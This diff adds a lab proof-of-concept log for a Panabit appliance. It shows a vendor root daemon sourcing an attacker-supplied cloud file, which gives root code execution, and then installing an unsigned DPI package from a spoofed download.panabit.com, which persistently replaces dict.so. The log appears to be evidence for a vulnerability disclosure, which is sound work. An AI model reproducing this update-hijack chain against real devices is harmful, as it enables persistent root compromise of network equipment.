@@ -1,0 +1,81 @@
+# (1) vendor daemon started by the vendor appctrl (as ajax_sys_news:83 does), then left alone;
+#     first cycle 120 s after start; switch "auto upgrade" is OFF (upgrade=0) - guest output
+=== [B4] daemon restarted through the vendor appctrl; auto-upgrade switch is OFF ===
+08:05:23
+20594     1 root     /bin/sh /usr/ramdisk/app/webui/bin/system_news_check
+[switch state]
+enable=1
+upgrade=0
+notice=0
+[dict.so before: vendor md5 2120e5c8a14344aa5a4f82533d9105e3]
+2120e5c8a14344aa5a4f82533d9105e3  /usr/panabit/bin/dict.so
+2120e5c8a14344aa5a4f82533d9105e3  /usr/ramdisk/bin/dict.so
+[waiting 140 s - nothing else is done]
+08:07:43
+[daemon after its first cycle]
+20594     1 root     /bin/sh /usr/ramdisk/app/webui/bin/system_news_check
+[marker: payload executed inside the vendor daemon]
+2026-12-29 08:07:20 sourced-cloud-info RCE: pid=20594 user=root uid=0 cmdline=/bin/sh /usr/ramdisk/app/webui/bin/system_news_check 
+[system_dpi.info written by the vendor daemon]
+check_time=1798502840
+file_md5=pocdeadbeef00000000000000000000
+news_type=1
+news_info=lab
+have_new=1
+dpi_check_stat=0
+[after ipe_monitor 'upgrade_sigdb']
+SUCCESS
+6ce83c842e63555b71f99e92994a8aa0  /usr/panabit/bin/dict.so
+6ce83c842e63555b71f99e92994a8aa0  /usr/ramdisk/bin/dict.so
+-rwxr-xr-x 1 root root 239116 Dec 29 08:07 /usr/panabit/bin/dict.so
+B08-25 POC MARKER attacker-controlled dict.so (no signature check)
+[engine]
+cfgload=1
+exit=0
+
+# (2) attacker side: requests of that cycle (fake cloud log, UTC; the guest clock shows UTC+8)
+2026-12-29T00:05:20Z lab-channel "GET /cmd" -> b4_daemon.sh (1487 bytes)
+2026-12-29T00:07:20Z conn#97 TLSv1.3 TLS_AES_256_GCM_SHA384 host=download.panabit.com:9443 "GET /api/DPI_TANGr7p5.info" -> 200 477 bytes (attacker DPI info, self-signed cert accepted)
+2026-12-29T00:07:20Z conn#98 TLSv1.3 TLS_AES_256_GCM_SHA384 host=download.panabit.com:9443 "GET /json/index.php?r=package&action=download_package&file_md5=pocdeadbeef00000000000000000000" -> 200 431901 bytes dpi.pdb sha256=9da8e6b07f2eb62a (attacker package)
+
+# (3) same function through the web UI "check now" button path (ajax_sys_news:114):
+#     /usr/ramdisk/app/webui/bin/system_news_check get_dpi_news - guest output
+08:01:24
+exit=0
+08:01:25
+[/usr/ramdisk/upgrade right after the call]
+total 1404
+drwxr-xr-x  2 root root     100 Dec 29 08:01 .
+drwxrwxrwt 12 root root     260 Dec 29 08:01 ..
+-rw-r--r--  1 root root      78 Aug 27  2025 attacker_marker.txt
+-rw-r--r--  1 root root  239116 Aug 27  2025 dict.so
+-rwxr-xr-x  1 root root 1189048 Aug 27  2025 dpi.so
+attacker-controlled file extracted from the unsigned DPI package (B08-25 PoC)
+[marker written by the sourced cloud file]
+2026-12-29 08:01:24 sourced-cloud-info RCE: pid=11287 user=root uid=0 cmdline=/bin/sh /usr/ramdisk/app/webui/bin/system_news_check get_dpi_news 
+[system_dpi.info written by the vendor script]
+check_time=1798502484
+file_md5=pocdeadbeef00000000000000000000
+news_type=1
+news_info=lab
+have_new=1
+dpi_check_stat=0
+[after ipe_monitor handled 'upgrade_sigdb']
+total 0
+drwxr-xr-x  2 root root  40 Dec 29 08:01 .
+drwxrwxrwt 12 root root 260 Dec 29 08:01 ..
+SUCCESS
+[engine files - vendor md5: dict.so 2120e5c8a14344aa5a4f82533d9105e3, dpi.so 9afca02f8f148da3c19391e495c1836d]
+9afca02f8f148da3c19391e495c1836d  /usr/ramdisk/bin/dpi.so
+6ce83c842e63555b71f99e92994a8aa0  /usr/ramdisk/bin/dict.so
+9afca02f8f148da3c19391e495c1836d  /usr/panabit/bin/dpi.so
+6ce83c842e63555b71f99e92994a8aa0  /usr/panabit/bin/dict.so
+-rwxr-xr-x 1 root root 239116 Dec 29 08:01 /usr/panabit/bin/dict.so
+-rwxr-xr-x 1 root root 239116 Dec 29 08:01 /usr/ramdisk/bin/dict.so
+[attacker marker inside the persistent /usr/panabit/bin/dict.so]
+B08-25 POC MARKER attacker-controlled dict.so (no signature check)
+[engine still alive]
+  453 root     /usr/ramdisk/bin/panaos
+  547 root     /usr/ramdisk/bin/panaos
+cfgload=1
+exit=0
